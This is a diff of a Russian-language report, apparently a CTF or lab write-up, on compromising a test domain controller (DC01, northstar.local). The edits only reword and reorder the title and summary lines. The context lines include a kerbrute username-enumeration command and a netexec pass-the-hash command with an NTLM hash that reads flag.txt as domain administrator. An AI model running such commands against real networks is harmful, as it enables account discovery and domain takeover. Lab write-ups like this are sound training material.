@@ -1,7 +1,7 @@
 
-
-Целевой хост: 192.168.2.250 (DC01, northstar.local)
+Отчёт о проведении работ по хосту 192.168.2.250 (DC01, northstar.local)
 Дата проведения: 12.12.2026
+Целевой хост: 192.168.2.250 (DC01, northstar.local)
 Операционная система цели: Windows Server 2022 Build 20348 (CPE: cpe:/o:microsoft:windows_server_2022)
 Итог: получен доступ уровня доменного администратора, прочитан flag.txt
 1. Аннотация
@@ -136,7 +136,7 @@ sudo mv /tmp/kerbrute /usr/local/bin/kerbrute
 kerbrute userenum --dc 192.168.2.250 -d northstar.local \
   /usr/share/seclists/Usernames/xato-net-10-million-usernames.txt
 
-Результат: валидные пользователи:
+Результат — валидные пользователи:
 
     victor@northstar.local
 
@@ -446,3 +446,4 @@ bash
 
 netexec smb 192.168.2.250 -u 'Администратор' -H 66c7040390e370fe9219098305c1948d -x 'type C:\Users\836D~1\Desktop\flag.txt' --codec cp866
 
+Итог: доступ уровня доменного администратора получен, flag.txt прочитан.
